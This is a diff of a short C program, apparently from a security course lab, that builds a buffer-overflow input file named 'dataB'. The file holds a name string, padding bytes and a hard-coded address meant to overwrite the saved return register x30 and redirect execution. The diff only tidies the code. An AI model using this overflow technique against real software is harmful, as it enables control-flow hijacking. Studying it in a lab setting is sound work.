@@ -7,17 +7,18 @@
 
 int main() {
     FILE* psFile;
-    unsigned long targetAddr = 0x400890;
+    unsigned long targetAddr;
     psFile = fopen("dataB", "w");
     int buffer;
 
     char name[] = "Vincent and Rashmiya";
     fwrite(&name, sizeof(char), sizeof name, psFile);
 
-    for (buffer = 21; buffer <= 47; buffer++) {
+    for (buffer = 21; buffer < 48; buffer++) {
         fputc('B', psFile);
     }
-
+    
+    targetAddr = 0x400890;
     /*writes the new x30 address into the 48th byte*/
     fwrite(&targetAddr, sizeof(unsigned long), 1, psFile);
 
